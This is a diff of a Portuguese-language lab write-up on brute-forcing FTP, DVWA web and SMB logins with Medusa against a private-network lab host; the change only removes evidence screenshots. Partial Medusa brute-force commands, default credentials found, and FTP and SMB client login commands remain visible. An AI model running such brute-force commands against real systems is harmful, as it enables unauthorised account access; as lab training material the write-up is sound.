@@ -55,7 +55,7 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ft
 * Credencial identificada: `msfadmin:msfadmin`
 * Acesso validado via cliente padrão: `ftp 192.168.56.102`
 
-![Evidência FTP](images/02-medusa-ftp.png)
+
 
 ---
 
@@ -74,7 +74,6 @@ medusa -h 192.168.56.102 -u admin -P wordlists/passwords.txt -M http \
 **Resultado e validação:**
 * Credencial identificada: `admin:password`
 
-![Evidência DVWA](images/03-medusa-dvwa.png)
 
 ---
 
@@ -97,7 +96,7 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -p msfadmin -M smbnt
 **Resultado e validação:**
 * Acesso validado via cliente SMB: `smbclient //192.168.56.102/tmp -U msfadmin`
 
-![Evidência SMB](images/04-medusa-smb.png)
+
 
 ---
 
